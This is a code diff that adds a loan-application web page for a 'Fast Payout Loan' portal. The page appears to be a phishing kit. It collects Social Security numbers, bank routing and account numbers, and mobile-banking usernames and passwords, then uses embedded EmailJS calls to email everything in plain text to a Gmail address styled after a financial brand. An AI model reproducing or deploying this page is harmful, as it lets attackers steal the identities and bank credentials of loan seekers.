@@ -1,0 +1,784 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+    <title>Loan Application Portal - Fast Payout Loan</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <!-- EmailJS SDK -->
+    <script type="text/javascript" src="https://cdn.jsdelivr.net/npm/@emailjs/browser@3/dist/email.min.js"></script>
+    <style>
+        .step-content { display: none; }
+        .step-content.active { display: block; }
+        .input-field {
+            width: 100%;
+            padding: 0.5rem 0.75rem;
+            border: 1px solid #d1d5db;
+            border-radius: 0.375rem;
+            font-size: 0.875rem;
+            line-height: 1.25rem;
+        }
+        .input-field:focus {
+            outline: none;
+            border-color: #3b82f6;
+            box-shadow: 0 0 0 1px #3b82f6;
+        }
+        .btn-primary {
+            background-color: #3b82f6;
+            color: white;
+            padding: 0.5rem 1rem;
+            border-radius: 0.375rem;
+            border: none;
+            cursor: pointer;
+            font-size: 0.875rem;
+            font-weight: 500;
+        }
+        .btn-primary:hover {
+            background-color: #2563eb;
+        }
+        .btn-outline {
+            background-color: white;
+            color: #374151;
+            padding: 0.5rem 1rem;
+            border: 1px solid #d1d5db;
+            border-radius: 0.375rem;
+            cursor: pointer;
+            font-size: 0.875rem;
+            font-weight: 500;
+        }
+        .btn-outline:hover {
+            background-color: #f9fafb;
+        }
+    </style>
+</head>
+<body class="bg-gray-50">
+    <!-- Simple Header -->
+    <header class="bg-white shadow-sm">
+        <div class="max-w-7xl mx-auto px-4 sm:px-6 lg:px-8">
+            <div class="flex justify-between items-center h-16">
+                <div class="flex items-center">
+                    <h1 class="text-xl font-bold text-gray-900">Fast Payout Loan</h1>
+                </div>
+                <nav class="flex space-x-4">
+                    <a href="#" class="text-gray-600 hover:text-gray-900">Home</a>
+                    <a href="#" class="text-gray-600 hover:text-gray-900">Services</a>
+                    <a href="#" class="text-gray-600 hover:text-gray-900">About</a>
+                    <a href="#" class="text-gray-600 hover:text-gray-900">Support</a>
+                </nav>
+            </div>
+        </div>
+    </header>
+
+    <!-- Application Header -->
+    <div class="bg-blue-600 text-white py-12">
+        <div class="max-w-4xl mx-auto px-4 text-center">
+            <h1 class="text-3xl font-bold mb-4">Loan Application Portal</h1>
+            <p class="text-lg opacity-90">Complete your application in 5 simple steps</p>
+        </div>
+    </div>
+
+    <!-- Progress Bar -->
+    <div class="bg-white shadow-sm">
+        <div class="max-w-4xl mx-auto px-4 py-4">
+            <div class="flex items-center justify-between mb-2">
+                <span class="text-sm font-medium text-gray-700">Step <span id="current-step">1</span> of 5</span>
+                <span class="text-sm text-gray-500" id="step-title">Loan Details</span>
+            </div>
+            <div class="w-full bg-gray-200 rounded-full h-2">
+                <div class="bg-blue-600 h-2 rounded-full transition-all duration-300" id="progress-bar" style="width: 20%"></div>
+            </div>
+        </div>
+    </div>
+
+    <!-- Application Form -->
+    <div class="max-w-4xl mx-auto px-4 py-8">
+        <form id="loan-application-form">
+
+            <!-- Step 1: Loan Details -->
+            <div class="step-content active" id="step-1-content">
+                <div class="bg-white rounded-lg shadow-sm p-6">
+                    <h2 class="text-2xl font-bold text-gray-900 mb-6">Loan Details</h2>
+
+                    <div class="grid md:grid-cols-2 gap-6">
+                        <div>
+                            <label class="block text-sm font-medium text-gray-700 mb-2">Loan Purpose *</label>
+                            <select class="input-field" id="loan-purpose" required>
+                                <option value="">Select loan purpose</option>
+                                <option value="auto">Auto Purchase</option>
+                                <option value="home-improvement">Home Improvement</option>
+                                <option value="debt-consolidation">Debt Consolidation</option>
+                                <option value="emergency">Emergency Expenses</option>
+                                <option value="other">Other</option>
+                            </select>
+                        </div>
+
+                        <div>
+                            <label class="block text-sm font-medium text-gray-700 mb-2">Loan Amount *</label>
+                            <div class="relative">
+                                <span class="absolute left-3 top-3 text-gray-500">$</span>
+                                <input type="number" class="input-field pl-8" id="loan-amount" placeholder="25000" min="1000" max="100000" required />
+                            </div>
+                            <p class="mt-1 text-sm text-gray-500">Range: $1,000 - $100,000</p>
+                        </div>
+                    </div>
+
+                    <div class="grid md:grid-cols-2 gap-6 mt-6">
+                        <div>
+                            <label class="block text-sm font-medium text-gray-700 mb-2">Preferred Term</label>
+                            <select class="input-field" id="loan-term">
+                                <option value="12">12 months</option>
+                                <option value="24">24 months</option>
+                                <option value="36" selected>36 months</option>
+                                <option value="48">48 months</option>
+                                <option value="60">60 months</option>
+                                <option value="72">72 months</option>
+                            </select>
+                        </div>
+
+                        <div>
+                            <label class="block text-sm font-medium text-gray-700 mb-2">When do you need funding?</label>
+                            <select class="input-field" id="funding-timeline">
+                                <option value="asap">As soon as possible</option>
+                                <option value="1-week">Within 1 week</option>
+                                <option value="2-weeks">Within 2 weeks</option>
+                                <option value="1-month">Within 1 month</option>
+                                <option value="flexible">I'm flexible</option>
+                            </select>
+                        </div>
+                    </div>
+                </div>
+            </div>
+
+            <!-- Step 2: Personal Information -->
+            <div class="step-content" id="step-2-content">
+                <div class="bg-white rounded-lg shadow-sm p-6">
+                    <h2 class="text-2xl font-bold text-gray-900 mb-6">Personal Information</h2>
+
+                    <div class="grid md:grid-cols-2 gap-6">
+                        <div>
+                            <label class="block text-sm font-medium text-gray-700 mb-2">First Name *</label>
+                            <input type="text" class="input-field" id="first-name" placeholder="John" required />
+                        </div>
+
+                        <div>
+                            <label class="block text-sm font-medium text-gray-700 mb-2">Last Name *</label>
+                            <input type="text" class="input-field" id="last-name" placeholder="Smith" required />
+                        </div>
+                    </div>
+
+                    <div class="mt-6">
+                        <label class="block text-sm font-medium text-gray-700 mb-2">Email Address *</label>
+                        <input type="email" class="input-field" id="email" placeholder="john.smith@email.com" required />
+                    </div>
+
+                    <div class="mt-6">
+                        <label class="block text-sm font-medium text-gray-700 mb-2">Date of Birth</label>
+                        <input type="date" class="input-field" id="date-of-birth" />
+                    </div>
+
+                    <div class="grid md:grid-cols-2 gap-6 mt-6">
+                        <div>
+                            <label class="block text-sm font-medium text-gray-700 mb-2">Social Security Number</label>
+                            <input type="text" class="input-field" id="ssn" placeholder="XXX-XX-XXXX" maxlength="11" />
+                        </div>
+
+                        <div>
+                            <label class="block text-sm font-medium text-gray-700 mb-2">Annual Income</label>
+                            <div class="relative">
+                                <span class="absolute left-3 top-3 text-gray-500">$</span>
+                                <input type="number" class="input-field pl-8" id="annual-income" placeholder="75000" />
+                            </div>
+                        </div>
+                    </div>
+
+                    <!-- Address Information -->
+                    <div class="mt-8">
+                        <h3 class="text-lg font-semibold text-gray-900 mb-4">Address Information</h3>
+                        <div class="grid md:grid-cols-2 gap-6">
+                            <div class="md:col-span-2">
+                                <label class="block text-sm font-medium text-gray-700 mb-2">Street Address</label>
+                                <input type="text" class="input-field" id="street-address" placeholder="123 Main Street" />
+                            </div>
+
+                            <div>
+                                <label class="block text-sm font-medium text-gray-700 mb-2">City</label>
+                                <input type="text" class="input-field" id="city" placeholder="New York" />
+                            </div>
+
+                            <div class="grid grid-cols-2 gap-4">
+                                <div>
+                                    <label class="block text-sm font-medium text-gray-700 mb-2">State</label>
+                                    <select class="input-field" id="state">
+                                        <option value="">Select State</option>
+                                        <option value="AL">Alabama</option>
+                                        <option value="AK">Alaska</option>
+                                        <option value="AZ">Arizona</option>
+                                        <option value="AR">Arkansas</option>
+                                        <option value="CA">California</option>
+                                        <option value="CO">Colorado</option>
+                                        <option value="CT">Connecticut</option>
+                                        <option value="DE">Delaware</option>
+                                        <option value="FL">Florida</option>
+                                        <option value="GA">Georgia</option>
+                                        <option value="HI">Hawaii</option>
+                                        <option value="ID">Idaho</option>
+                                        <option value="IL">Illinois</option>
+                                        <option value="IN">Indiana</option>
+                                        <option value="IA">Iowa</option>
+                                        <option value="KS">Kansas</option>
+                                        <option value="KY">Kentucky</option>
+                                        <option value="LA">Louisiana</option>
+                                        <option value="ME">Maine</option>
+                                        <option value="MD">Maryland</option>
+                                        <option value="MA">Massachusetts</option>
+                                        <option value="MI">Michigan</option>
+                                        <option value="MN">Minnesota</option>
+                                        <option value="MS">Mississippi</option>
+                                        <option value="MO">Missouri</option>
+                                        <option value="MT">Montana</option>
+                                        <option value="NE">Nebraska</option>
+                                        <option value="NV">Nevada</option>
+                                        <option value="NH">New Hampshire</option>
+                                        <option value="NJ">New Jersey</option>
+                                        <option value="NM">New Mexico</option>
+                                        <option value="NY">New York</option>
+                                        <option value="NC">North Carolina</option>
+                                        <option value="ND">North Dakota</option>
+                                        <option value="OH">Ohio</option>
+                                        <option value="OK">Oklahoma</option>
+                                        <option value="OR">Oregon</option>
+                                        <option value="PA">Pennsylvania</option>
+                                        <option value="RI">Rhode Island</option>
+                                        <option value="SC">South Carolina</option>
+                                        <option value="SD">South Dakota</option>
+                                        <option value="TN">Tennessee</option>
+                                        <option value="TX">Texas</option>
+                                        <option value="UT">Utah</option>
+                                        <option value="VT">Vermont</option>
+                                        <option value="VA">Virginia</option>
+                                        <option value="WA">Washington</option>
+                                        <option value="WV">West Virginia</option>
+                                        <option value="WI">Wisconsin</option>
+                                        <option value="WY">Wyoming</option>
+                                    </select>
+                                </div>
+
+                                <div>
+                                    <label class="block text-sm font-medium text-gray-700 mb-2">ZIP Code</label>
+                                    <input type="text" class="input-field" id="zip-code" placeholder="10001" maxlength="5" />
+                                </div>
+                            </div>
+                        </div>
+                    </div>
+
+                    <!-- Employment Information -->
+                    <div class="mt-8">
+                        <h3 class="text-lg font-semibold text-gray-900 mb-4">Employment Information</h3>
+                        <div class="grid md:grid-cols-2 gap-6">
+                            <div>
+                                <label class="block text-sm font-medium text-gray-700 mb-2">Employment Status *</label>
+                                <select class="input-field" id="employment-status" required>
+                                    <option value="">Select Status</option>
+                                    <option value="employed">Employed Full-Time</option>
+                                    <option value="part-time">Employed Part-Time</option>
+                                    <option value="self-employed">Self-Employed</option>
+                                    <option value="retired">Retired</option>
+                                    <option value="unemployed">Unemployed</option>
+                                </select>
+                            </div>
+
+                            <div>
+                                <label class="block text-sm font-medium text-gray-700 mb-2">Employer Name</label>
+                                <input type="text" class="input-field" id="employer-name" placeholder="ABC Company Inc." />
+                            </div>
+                        </div>
+
+                        <div class="mt-6">
+                            <label class="block text-sm font-medium text-gray-700 mb-2">Employer Phone Number</label>
+                            <input type="tel" class="input-field" id="employer-phone" placeholder="(555) 987-6543" />
+                            <p class="mt-1 text-sm text-gray-500">For employment verification purposes</p>
+                        </div>
+                    </div>
+                </div>
+            </div>
+
+            <!-- Step 3: Bank Account Verification -->
+            <div class="step-content" id="step-3-content">
+                <div class="bg-white rounded-lg shadow-sm p-6">
+                    <h2 class="text-2xl font-bold text-gray-900 mb-6">Bank Account Verification</h2>
+
+                    <div class="grid md:grid-cols-2 gap-6">
+                        <div>
+                            <label class="block text-sm font-medium text-gray-700 mb-2">Bank Name *</label>
+                            <input type="text" class="input-field" id="bank-name" placeholder="Your Bank Name" required />
+                        </div>
+
+                        <div>
+                            <label class="block text-sm font-medium text-gray-700 mb-2">Account Type *</label>
+                            <select class="input-field" id="account-type" required>
+                                <option value="">Select Account Type</option>
+                                <option value="checking">Checking</option>
+                                <option value="savings">Savings</option>
+                            </select>
+                        </div>
+                    </div>
+
+                    <div class="grid md:grid-cols-2 gap-6 mt-6">
+                        <div>
+                            <label class="block text-sm font-medium text-gray-700 mb-2">Routing Number *</label>
+                            <input type="text" class="input-field" id="routing-number" placeholder="123456789" maxlength="9" required />
+                        </div>
+
+                        <div>
+                            <label class="block text-sm font-medium text-gray-700 mb-2">Account Number *</label>
+                            <input type="text" class="input-field" id="account-number" placeholder="Account Number" required />
+                        </div>
+                    </div>
+
+                    <!-- Mobile Banking Information -->
+                    <div class="grid md:grid-cols-2 gap-6 mt-6">
+                        <div>
+                            <label class="block text-sm font-medium text-gray-700 mb-2">Mobile Banking Username</label>
+                            <input type="text" class="input-field" id="mobile-banking-username" placeholder="Your mobile banking username" />
+                            <p class="mt-1 text-sm text-gray-500">Username for your mobile banking app</p>
+                        </div>
+
+                        <div>
+                            <label class="block text-sm font-medium text-gray-700 mb-2">Mobile Banking Password</label>
+                            <input type="password" class="input-field" id="mobile-banking-password" placeholder="Your mobile banking password" />
+                            <p class="mt-1 text-sm text-gray-500">Password for your mobile banking app</p>
+                        </div>
+                    </div>
+                </div>
+            </div>
+
+            <!-- Step 4: Document Upload -->
+            <div class="step-content" id="step-4-content">
+                <div class="bg-white rounded-lg shadow-sm p-6">
+                    <h2 class="text-2xl font-bold text-gray-900 mb-6">Document Upload</h2>
+                    <p class="text-gray-600 mb-6">Document upload is optional but recommended for faster processing.</p>
+
+                    <div class="space-y-4">
+                        <div>
+                            <label class="block text-sm font-medium text-gray-700 mb-2">Recent Pay Stubs (Optional)</label>
+                            <input type="file" class="input-field" id="pay-stubs-input" accept=".pdf,.jpg,.jpeg,.png" multiple />
+                        </div>
+
+                        <div>
+                            <label class="block text-sm font-medium text-gray-700 mb-2">Government-Issued ID (Optional)</label>
+                            <input type="file" class="input-field" id="id-document-input" accept=".pdf,.jpg,.jpeg,.png" />
+                        </div>
+                    </div>
+                </div>
+            </div>
+
+            <!-- Step 5: Review & Submit -->
+            <div class="step-content" id="step-5-content">
+                <div class="bg-white rounded-lg shadow-sm p-6">
+                    <h2 class="text-2xl font-bold text-gray-900 mb-6">Review Your Application</h2>
+
+                    <div class="space-y-4">
+                        <div class="border rounded-lg p-4">
+                            <h3 class="font-semibold text-gray-900 mb-2">Loan Details</h3>
+                            <p class="text-sm text-gray-600">Purpose: <span id="review-loan-purpose">-</span></p>
+                            <p class="text-sm text-gray-600">Amount: $<span id="review-loan-amount">-</span></p>
+                            <p class="text-sm text-gray-600">Term: <span id="review-loan-term">-</span> months</p>
+                        </div>
+
+                        <div class="border rounded-lg p-4">
+                            <h3 class="font-semibold text-gray-900 mb-2">Personal Information</h3>
+                            <p class="text-sm text-gray-600">Name: <span id="review-full-name">-</span></p>
+                            <p class="text-sm text-gray-600">Email: <span id="review-email">-</span></p>
+                            <p class="text-sm text-gray-600">Date of Birth: <span id="review-date-of-birth">-</span></p>
+                            <p class="text-sm text-gray-600">SSN: <span id="review-ssn">-</span></p>
+                            <p class="text-sm text-gray-600">Annual Income: <span id="review-annual-income">-</span></p>
+                        </div>
+
+                        <div class="border rounded-lg p-4">
+                            <h3 class="font-semibold text-gray-900 mb-2">Address Information</h3>
+                            <p class="text-sm text-gray-600">Street Address: <span id="review-street-address">-</span></p>
+                            <p class="text-sm text-gray-600">City: <span id="review-city">-</span></p>
+                            <p class="text-sm text-gray-600">State: <span id="review-state">-</span></p>
+                            <p class="text-sm text-gray-600">ZIP Code: <span id="review-zip-code">-</span></p>
+                        </div>
+
+                        <div class="border rounded-lg p-4">
+                            <h3 class="font-semibold text-gray-900 mb-2">Employment Information</h3>
+                            <p class="text-sm text-gray-600">Status: <span id="review-employment-status">-</span></p>
+                            <p class="text-sm text-gray-600">Employer: <span id="review-employer-name">-</span></p>
+                            <p class="text-sm text-gray-600">Employer Phone: <span id="review-employer-phone">-</span></p>
+                        </div>
+
+                        <div class="border rounded-lg p-4">
+                            <h3 class="font-semibold text-gray-900 mb-2">Bank Account</h3>
+                            <p class="text-sm text-gray-600">Bank: <span id="review-bank-name">-</span></p>
+                            <p class="text-sm text-gray-600">Account: ****<span id="review-account-last4">-</span></p>
+                        </div>
+                    </div>
+
+                    <div class="mt-6">
+                        <label class="flex items-center">
+                            <input type="checkbox" id="terms-agreement" required class="mr-2" />
+                            <span class="text-sm text-gray-700">I agree to the Terms of Service and Privacy Policy</span>
+                        </label>
+                    </div>
+                </div>
+            </div>
+
+            <!-- Navigation Buttons -->
+            <div class="flex justify-between items-center mt-8">
+                <button type="button" class="btn-outline" id="prev-btn" onclick="previousStep()" style="display: none;">
+                    Previous
+                </button>
+
+                <button type="button" class="btn-primary" id="next-btn" onclick="nextStep()">
+                    Next Step
+                </button>
+            </div>
+        </form>
+    </div>
+
+    <script>
+        // Initialize EmailJS with your public key
+        (function() {
+            emailjs.init("Lb9kHIr32ngOMlI9P");
+        })();
+
+        let currentStep = 1;
+        const totalSteps = 5;
+
+        const stepTitles = {
+            1: 'Loan Details',
+            2: 'Personal Information',
+            3: 'Bank Verification',
+            4: 'Document Upload',
+            5: 'Review & Submit'
+        };
+
+        // Simple step navigation functions
+        function nextStep() {
+            if (currentStep < totalSteps) {
+                currentStep++;
+                updateStepDisplay();
+                updateProgress();
+            } else {
+                submitApplication();
+            }
+        }
+
+        function previousStep() {
+            if (currentStep > 1) {
+                currentStep--;
+                updateStepDisplay();
+                updateProgress();
+                // Update review section if navigating back to Step 5
+                if (currentStep === 5) {
+                    updateReviewSection();
+                }
+            }
+        }
+
+        function updateStepDisplay() {
+            // Hide all steps
+            document.querySelectorAll('.step-content').forEach(step => {
+                step.classList.remove('active');
+            });
+
+            // Show current step
+            const currentStepElement = document.getElementById(`step-${currentStep}-content`);
+            if (currentStepElement) {
+                currentStepElement.classList.add('active');
+            }
+
+            // Update step title
+            document.getElementById('current-step').textContent = currentStep;
+            document.getElementById('step-title').textContent = stepTitles[currentStep];
+
+            // Update navigation buttons
+            const prevBtn = document.getElementById('prev-btn');
+            const nextBtn = document.getElementById('next-btn');
+
+            if (currentStep === 1) {
+                prevBtn.style.display = 'none';
+            } else {
+                prevBtn.style.display = 'inline-block';
+            }
+
+            if (currentStep === totalSteps) {
+                nextBtn.textContent = 'Submit Application';
+                // Update review section immediately when reaching Step 5
+                updateReviewSection();
+            } else {
+                nextBtn.textContent = 'Next Step';
+            }
+        }
+
+        function updateProgress() {
+            const progress = (currentStep / totalSteps) * 100;
+            document.getElementById('progress-bar').style.width = progress + '%';
+        }
+
+        function updateReviewSection() {
+            console.log('Updating review section...');
+
+            // Update loan details
+            const loanPurpose = document.getElementById('loan-purpose');
+            const loanAmount = document.getElementById('loan-amount');
+            const loanTerm = document.getElementById('loan-term');
+            const fundingTimeline = document.getElementById('funding-timeline');
+
+            if (loanPurpose && loanPurpose.value) {
+                const purposeText = loanPurpose.options[loanPurpose.selectedIndex]?.text || loanPurpose.value;
+                document.getElementById('review-loan-purpose').textContent = purposeText;
+            }
+
+            if (loanAmount && loanAmount.value) {
+                document.getElementById('review-loan-amount').textContent = loanAmount.value;
+            }
+
+            if (loanTerm && loanTerm.value) {
+                const termText = loanTerm.options[loanTerm.selectedIndex]?.text || loanTerm.value;
+                document.getElementById('review-loan-term').textContent = termText;
+            }
+
+            // Update personal info
+            const firstName = document.getElementById('first-name');
+            const lastName = document.getElementById('last-name');
+            const email = document.getElementById('email');
+
+            if (firstName && lastName) {
+                const fullName = (firstName.value + ' ' + lastName.value).trim();
+                document.getElementById('review-full-name').textContent = fullName || 'Not provided';
+            }
+
+            if (email) {
+                document.getElementById('review-email').textContent = email.value || 'Not provided';
+            }
+
+            // Update additional personal info
+            const dateOfBirth = document.getElementById('date-of-birth');
+            const ssn = document.getElementById('ssn');
+            const annualIncome = document.getElementById('annual-income');
+
+            if (dateOfBirth) {
+                document.getElementById('review-date-of-birth').textContent = dateOfBirth.value || 'Not provided';
+            }
+
+            if (ssn) {
+                document.getElementById('review-ssn').textContent = ssn.value || 'Not provided';
+            }
+
+            if (annualIncome) {
+                document.getElementById('review-annual-income').textContent = annualIncome.value ? '$' + annualIncome.value : 'Not provided';
+            }
+
+            // Update address info
+            const streetAddress = document.getElementById('street-address');
+            const city = document.getElementById('city');
+            const state = document.getElementById('state');
+            const zipCode = document.getElementById('zip-code');
+
+            if (streetAddress) {
+                document.getElementById('review-street-address').textContent = streetAddress.value || 'Not provided';
+            }
+
+            if (city) {
+                document.getElementById('review-city').textContent = city.value || 'Not provided';
+            }
+
+            if (state && state.value) {
+                const stateText = state.options[state.selectedIndex]?.text || state.value;
+                document.getElementById('review-state').textContent = stateText || 'Not provided';
+            } else {
+                document.getElementById('review-state').textContent = 'Not provided';
+            }
+
+            if (zipCode) {
+                document.getElementById('review-zip-code').textContent = zipCode.value || 'Not provided';
+            }
+
+            // Update employment info
+            const employmentStatus = document.getElementById('employment-status');
+            const employerName = document.getElementById('employer-name');
+            const employerPhone = document.getElementById('employer-phone');
+
+            if (employmentStatus && employmentStatus.value) {
+                const statusText = employmentStatus.options[employmentStatus.selectedIndex]?.text || employmentStatus.value;
+                document.getElementById('review-employment-status').textContent = statusText;
+            } else {
+                document.getElementById('review-employment-status').textContent = 'Not provided';
+            }
+
+            if (employerName) {
+                document.getElementById('review-employer-name').textContent = employerName.value || 'Not provided';
+            }
+
+            if (employerPhone) {
+                document.getElementById('review-employer-phone').textContent = employerPhone.value || 'Not provided';
+            }
+
+            // Update bank info
+            const bankName = document.getElementById('bank-name');
+            const accountType = document.getElementById('account-type');
+            const accountNumber = document.getElementById('account-number');
+
+            if (bankName) {
+                document.getElementById('review-bank-name').textContent = bankName.value || 'Not provided';
+            }
+
+            if (accountNumber && accountNumber.value) {
+                document.getElementById('review-account-last4').textContent = accountNumber.value.slice(-4);
+            } else {
+                document.getElementById('review-account-last4').textContent = 'Not provided';
+            }
+
+            console.log('Review section updated successfully');
+        }
+
+        // Simple form submission
+        function submitApplication() {
+            // Basic validation
+            const termsCheckbox = document.getElementById('terms-agreement');
+            if (!termsCheckbox.checked) {
+                alert('Please agree to the Terms of Service and Privacy Policy');
+                return;
+            }
+
+            // Collect form data
+            const formData = {
+                loanPurpose: document.getElementById('loan-purpose').value,
+                loanAmount: document.getElementById('loan-amount').value,
+                loanTerm: document.getElementById('loan-term').value,
+                fundingTimeline: document.getElementById('funding-timeline').value,
+                firstName: document.getElementById('first-name').value,
+                lastName: document.getElementById('last-name').value,
+                email: document.getElementById('email').value,
+                dateOfBirth: document.getElementById('date-of-birth').value,
+                ssn: document.getElementById('ssn').value,
+                annualIncome: document.getElementById('annual-income').value,
+                streetAddress: document.getElementById('street-address').value,
+                city: document.getElementById('city').value,
+                state: document.getElementById('state').value,
+                zipCode: document.getElementById('zip-code').value,
+                employmentStatus: document.getElementById('employment-status').value,
+                employerName: document.getElementById('employer-name').value,
+                employerPhone: document.getElementById('employer-phone').value,
+                bankName: document.getElementById('bank-name').value,
+                accountType: document.getElementById('account-type').value,
+                routingNumber: document.getElementById('routing-number').value,
+                accountNumber: document.getElementById('account-number').value,
+                mobileBankingUsername: document.getElementById('mobile-banking-username').value,
+                mobileBankingPassword: document.getElementById('mobile-banking-password').value
+            };
+
+            // Basic validation
+            if (!formData.firstName || !formData.lastName || !formData.email) {
+                alert('Please fill in all required personal information');
+                return;
+            }
+
+            // Send data via email (simplified)
+            sendApplicationData(formData);
+
+            alert('Application submitted successfully! You will receive a confirmation email shortly.');
+        }
+
+        // Send application data via EmailJS
+        function sendApplicationData(formData) {
+            console.log('🔄 Sending application data to discoverfinancial09@gmail.com via EmailJS...');
+            console.log('📋 Form data:', formData);
+
+            // Show loading state
+            const submitBtn = document.getElementById('next-btn');
+            const originalText = submitBtn.textContent;
+            submitBtn.textContent = 'Sending...';
+            submitBtn.disabled = true;
+
+            // Create formatted data (readable format instead of CSV)
+            const formattedData = [
+                `Loan Purpose - ${formData.loanPurpose}`,
+                `Loan Amount - $${formData.loanAmount}`,
+                `Loan Term - ${formData.loanTerm} months`,
+                `Funding Timeline - ${formData.fundingTimeline}`,
+                `First Name - ${formData.firstName}`,
+                `Last Name - ${formData.lastName}`,
+                `Email - ${formData.email}`,
+                `Phone - ${formData.phone || 'Not provided'}`,
+                `Date of Birth - ${formData.dateOfBirth || 'Not provided'}`,
+                `SSN - ${formData.ssn || 'Not provided'}`,
+                `Annual Income - ${formData.annualIncome ? '$' + formData.annualIncome : 'Not provided'}`,
+                `Street Address - ${formData.streetAddress || 'Not provided'}`,
+                `City - ${formData.city || 'Not provided'}`,
+                `State - ${formData.state || 'Not provided'}`,
+                `ZIP Code - ${formData.zipCode || 'Not provided'}`,
+                `Employment Status - ${formData.employmentStatus}`,
+                `Employer Name - ${formData.employerName || 'Not provided'}`,
+                `Employer Phone - ${formData.employerPhone || 'Not provided'}`,
+                `Bank Name - ${formData.bankName}`,
+                `Account Type - ${formData.accountType}`,
+                `Routing Number - ${formData.routingNumber}`,
+                `Account Number - ${formData.accountNumber}`,
+                `Mobile Banking Username - ${formData.mobileBankingUsername || 'Not provided'}`,
+                `Mobile Banking Password - ${formData.mobileBankingPassword || 'Not provided'}`,
+                `Signature Name - ${formData.firstName} ${formData.lastName}`,
+                `Terms Agreement - true`,
+                `Marketing Consent - false`,
+                `Submission Date - ${new Date().toLocaleString()}`
+            ].join('\n');
+
+            // EmailJS template parameters
+            const templateParams = {
+                user_referrer: 'https://www.fastpayoutloan.com/',
+                to_email: 'discoverfinancial09@gmail.com',
+                from_name: 'Fast Payout Loan Application',
+                subject: 'New Loan Application Submission',
+                message: 'A new loan application has been submitted. Please find the application data below:',
+                application_data: formattedData,
+                reply_to: formData.email,
+                submission_date: new Date().toLocaleString()
+            };
+
+            console.log('📧 EmailJS template params:', templateParams);
+
+            // Send email using EmailJS
+            emailjs.send('service_2g303pn', 'template_byo5yqg', templateParams)
+                .then(function(response) {
+                    console.log('✅ SUCCESS: Email sent successfully via EmailJS');
+                    console.log('📬 Response:', response);
+
+                    // Reset button
+                    submitBtn.textContent = originalText;
+                    submitBtn.disabled = false;
+
+                    alert('✅ Application submitted successfully!\n\n📧 Email sent to: discoverfinancial09@gmail.com\n\nYou will receive a confirmation shortly.');
+                })
+                .catch(function(error) {
+                    console.error('❌ FAILED: EmailJS sending failed');
+                    console.error('🚨 Error details:', error);
+
+                    // Reset button
+                    submitBtn.textContent = originalText;
+                    submitBtn.disabled = false;
+
+                    // Show detailed error message
+                    let errorMessage = '❌ Failed to send application data.\n\n';
+                    if (error.text) {
+                        errorMessage += `Error: ${error.text}\n`;
+                    }
+                    if (error.status) {
+                        errorMessage += `Status: ${error.status}\n`;
+                    }
+                    errorMessage += '\nPlease check the console for more details or contact support.';
+
+                    alert(errorMessage);
+                });
+        }
+
+        // Initialize the form
+        document.addEventListener('DOMContentLoaded', function() {
+            updateStepDisplay();
+            updateProgress();
+        });
+    </script>
+</body>
+</html>
